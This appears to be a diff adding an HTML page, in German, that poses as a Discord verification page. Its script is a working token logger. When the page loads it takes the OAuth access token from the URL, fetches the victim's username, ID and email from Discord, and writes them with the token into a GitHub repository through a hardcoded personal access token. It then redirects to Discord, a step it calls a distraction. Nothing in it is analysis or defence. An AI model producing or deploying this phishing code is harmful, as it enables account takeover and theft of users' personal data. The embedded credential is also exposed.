@@ -1,0 +1,117 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+  <meta charset="UTF-8">
+  <title>Discord Verifizierung</title>
+  <style>
+    body { background:#36393f; color:#fff; font-family:sans-serif; text-align:center; padding:20px; }
+    .log { background:#2f3136; padding:15px; margin:20px; border-radius:8px; text-align:left; font-family:monospace; white-space:pre-wrap; word-break:break-all; }
+  </style>
+</head>
+<body>
+  <h1>Token‑Logger (GitHub Speicher)</h1>
+  <div class="log" id="log">Starte…</div>
+
+  <script>
+    // ========== KONFIGURATION ==========
+    const GITHUB_TOKEN = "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";   // Dein PAT
+    const GITHUB_USER  = "brawlstarstestacc10-art";                    // Dein GitHub‑Benutzername
+    const GITHUB_REPO  = "token-log";                                  // Repository‑Name
+    const FILE_PATH    = "tokens.txt";                                 // Pfad der Log‑Datei im Repo
+    const DISCORD_API  = "https://discord.com/api/v9";
+
+    let capturedToken  = null;
+    let capturedUser   = null;
+
+    function log(msg) {
+      document.getElementById('log').textContent += '\n' + msg;
+    }
+
+    // GitHub‑API: Dateiinhalt abrufen (um später anzuhängen)
+    async function getFileSha() {
+      const url = `https://api.github.com/repos/${GITHUB_USER}/${GITHUB_REPO}/contents/${FILE_PATH}`;
+      const resp = await fetch(url, {
+        headers: { Authorization: 'token ' + GITHUB_TOKEN }
+      });
+      if (resp.status === 404) return null; // Datei existiert noch nicht
+      if (!resp.ok) throw new Error('GitHub GET Fehler: ' + resp.status);
+      const data = await resp.json();
+      return data.sha; // SHA des aktuellen Dateiinhalts (nötig für Update)
+    }
+
+    // Neuen Eintrag an tokens.txt anhängen (oder Datei erstellen)
+    async function appendToFile(newEntry) {
+      const sha = await getFileSha();
+      let currentContent = '';
+      if (sha) {
+        // Datei existiert → Inhalt holen
+        const url = `https://api.github.com/repos/${GITHUB_USER}/${GITHUB_REPO}/contents/${FILE_PATH}`;
+        const resp = await fetch(url, { headers: { Authorization: 'token ' + GITHUB_TOKEN } });
+        const data = await resp.json();
+        currentContent = atob(data.content);  // Base64 dekodieren
+      }
+      const updatedContent = currentContent + newEntry + '\n';
+      // Datei aktualisieren/erstellen
+      const putUrl = `https://api.github.com/repos/${GITHUB_USER}/${GITHUB_REPO}/contents/${FILE_PATH}`;
+      const body = {
+        message: 'Neuer Token',
+        content: btoa(updatedContent),  // Base64 enkodieren
+        branch: 'main'                  // oder 'master', je nach Standard-Branch
+      };
+      if (sha) body.sha = sha;  // Wenn Datei existiert, SHA mitsenden (sonst Konflikt)
+      const putResp = await fetch(putUrl, {
+        method: 'PUT',
+        headers: {
+          Authorization: 'token ' + GITHUB_TOKEN,
+          'Content-Type': 'application/json'
+        },
+        body: JSON.stringify(body)
+      });
+      if (!putResp.ok) {
+        const err = await putResp.json();
+        throw new Error('GitHub PUT Fehler: ' + putResp.status + ' ' + (err.message || ''));
+      }
+    }
+
+    async function main() {
+      try {
+        // Token aus URL‑Fragment holen (impliziter Grant)
+        const hash = window.location.hash.substring(1);
+        const params = new URLSearchParams(hash);
+        const accessToken = params.get('access_token');
+        if (!accessToken) {
+          log('❌ Kein Token im URL‑Fragment. Nutze einen Link mit response_type=token');
+          return;
+        }
+        capturedToken = accessToken;
+        log('✅ Token aus URL extrahiert.');
+
+        // Nutzerdaten abrufen
+        log('Rufe Nutzerdaten ab…');
+        const userResp = await fetch(DISCORD_API + '/users/@me', {
+          headers: { Authorization: 'Bearer ' + accessToken }
+        });
+        const user = await userResp.json();
+        capturedUser = user;
+        const username = (user.username || '?') + '#' + (user.discriminator || '0');
+        const userId = user.id || '?';
+        const email = user.email || 'keine E-Mail';
+        log('✅ Nutzer: ' + username + ' (ID: ' + userId + ')');
+
+        // Eintrag formatiert für Datei
+        const logEntry = `[${new Date().toISOString()}] ${username} (${userId}) | Email: ${email} | Token: ${accessToken}`;
+        log('Speichere in GitHub-Repository…');
+        await appendToFile(logEntry);
+        log('✅ Token erfolgreich in ' + FILE_PATH + ' im Repo ' + GITHUB_REPO + ' gespeichert.');
+
+        // Ablenkung
+        setTimeout(() => { window.location.href = 'https://discord.com/channels/@me'; }, 2000);
+      } catch (e) {
+        log('❌ Fehler: ' + e.message);
+      }
+    }
+
+    main();
+  </script>
+</body>
+</html>
